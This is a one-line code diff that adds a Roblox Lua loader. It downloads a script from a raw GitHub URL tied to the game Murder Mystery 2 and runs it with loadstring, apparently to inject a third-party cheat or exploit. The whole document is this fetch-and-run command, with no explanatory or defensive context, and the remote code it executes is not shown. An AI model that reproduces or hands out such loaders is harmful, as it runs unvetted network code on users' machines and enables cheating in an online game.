@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/ScriptBlox-VERIFIED/Murder-Mystery2/refs/heads/main/Zaza.Scripts/v172.63", true))()
